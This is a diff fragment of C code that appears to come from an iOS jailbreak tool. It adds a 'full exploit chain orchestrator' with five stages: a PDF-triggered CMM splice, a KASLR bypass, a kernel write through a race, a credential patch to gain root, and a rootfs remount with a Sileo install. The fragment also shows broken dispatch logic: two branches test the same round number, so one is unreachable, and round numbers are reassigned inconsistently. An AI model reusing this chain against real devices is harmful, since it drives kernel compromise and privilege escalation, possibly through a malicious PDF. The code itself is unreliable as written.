+        rlog("Running as root! Proceeding with persistence.\n\n");
+        rlog("[5a] Root FS remount (round 545)...\n");
+        r545_rootfs_remount();
+        state.rootfs_writable = 1;
+
+        rlog("\n[5b] Sileo bootstrap (round 546)...\n");
+        r546_sileo_bootstrap();
+        state.sileo_installed = 1;
+    } else {
+        rlog("[CHAIN] Not root (uid=%d) — cannot install Sileo.\n", getuid());
+        rlog("[CHAIN] On-device: stage 4 cred patch → uid=0 → round 545+546.\n\n");
+
+        rlog("Plan for Stage 5:\n");
+        rlog("  [5a] Create /var/jb directory tree\n");
+        rlog("  [5b] Initialize dpkg + APT sources\n");
+        rlog("  [5c] Download dpkg, apt, ldid, ellekit, Sileo\n");
+        rlog("  [5d] Extract and sign binaries\n");
+        rlog("  [5e] Register Sileo.app with SpringBoard\n");
+        rlog("  [5f] Kill SpringBoard to trigger respring\n");
+    }
+
+    gettimeofday(&stage_end, NULL);
+    double s5_ms = (stage_end.tv_sec - stage_start.tv_sec) * 1000.0 +
+                   (stage_end.tv_usec - stage_start.tv_usec) / 1000.0;
+    rlog("\nStage 5: %.1fms (%s)\n\n", s5_ms,
+         state.sileo_installed ? "SILEO INSTALLED" : "PENDING — needs root");
+
+    /* ========== Final Report ========== */
+    struct timeval chain_end;
+    gettimeofday(&chain_end, NULL);
+    double total_ms = (chain_end.tv_sec - chain_start.tv_sec) * 1000.0 +
+                      (chain_end.tv_usec - chain_start.tv_usec) / 1000.0;
+
+    rlog("╔══════════════════════════════════════════════╗\n");
+    rlog("║  CHAIN REPORT                               ║\n");
+    rlog("╚══════════════════════════════════════════════╝\n\n");
+
+    rlog("  Stage 1 (CMM splice):      %s\n",
+         state.cmm_splice_ok ? "DONE" : "PENDING (needs PDF context)");
+    rlog("  Stage 2 (KASLR bypass):    %s\n",
+         state.kaslr_bypassed ? "DONE" : "PENDING");
+    rlog("  Stage 3 (Kernel write):    %s\n",
+         state.kernel_write_ok ? "DONE" : "PENDING (needs CMM)");
+    rlog("  Stage 4 (Post-exploit):    %s\n",
+         state.cred_patched ? "DONE" : "PENDING (needs kernel write)");
+    rlog("  Stage 5 (Sileo install):   %s\n",
+         state.sileo_installed ? "DONE" : "PENDING (needs root)");
+    rlog("\n");
+    rlog("  Total chain time: %.1fms\n", total_ms);
+    rlog("  Stage timing: S1=%.1f S2=%.1f S3=%.1f S4=%.1f S5=%.1fms\n",
+         s1_ms, s2_ms, s3_ms, s4_ms, s5_ms);
+
+    int stages_done = state.cmm_splice_ok + state.kaslr_bypassed +
+                      state.kernel_write_ok + state.cred_patched +
+                      state.sileo_installed;
+    rlog("\n  Progress: %d/5 stages complete\n", stages_done);
+
+    if (stages_done == 5) {
+        rlog("\n  *** JAILBREAK COMPLETE — Sileo installed ***\n");
+        rlog("  Open Sileo from home screen.\n");
+    } else {
+        rlog("\n  Next steps:\n");
+        if (!state.cmm_splice_ok)
+            rlog("  → Trigger PDF rendering for CMM splice\n");
+        if (!state.kaslr_bypassed)
+            rlog("  → Run round 999 diagnostics, then KASLR rounds on-device\n");
+        if (!state.kernel_write_ok)
+            rlog("  → Run SPTM race (round 534) with cache+IPI assist\n");
+        if (!state.cred_patched)
+            rlog("  → Run proc walk (518) + credential patch (520)\n");
+        if (!state.sileo_installed)
+            rlog("  → Run rootfs remount (545) + Sileo install (546)\n");
+    }
+
+    rlog("\n=== Round 1000 complete ===\n");
 }
 
 static void aks_kaslr_probe(void) {
@@ -108672,22 +109398,40 @@ new_modes:
             r484_exploit();
             goto done;
         }
+        if (rounds == 1000) {
+            rlog("*** rounds=1000: FULL EXPLOIT CHAIN ORCHESTRATOR ***\n\n");
+            fflush(stdout);
+            r1000_full_chain();
+            goto done;
+        }
         if (rounds == 999) {
             rlog("*** rounds=999: Full diagnostic suite (all safe rounds) ***\n\n");
             fflush(stdout);
             r999_diagnostic_suite();
             goto done;
         }
-        if (rounds == 545) {
-            rlog("*** rounds=545: OOB read-back KASLR probe ***\n\n");
+        if (rounds == 547) {
+            rlog("*** rounds=547: OOB read-back KASLR probe ***\n\n");
             fflush(stdout);
-            r545_oob_readback_kaslr();
+            r547_oob_readback_kaslr();
             goto done;
         }
         if (rounds == 546) {
             rlog("*** rounds=546: Sileo bootstrap installer ***\n\n");
             fflush(stdout);
             r546_sileo_bootstrap();
+            goto done;
+        }
+        if (rounds == 548) {
+            rlog("*** rounds=548: MIE/EMTE detection + RO zone mapping ***\n\n");
+            fflush(stdout);
+            r548_mie_detection();
+            goto done;
+        }
+        if (rounds == 547) {
+            rlog("*** rounds=547: csops + RO zone heap spray ***\n\n");
+            fflush(stdout);
+            r547_csops_ro_spray();
             goto done;
         }
         if (rounds == 545) {
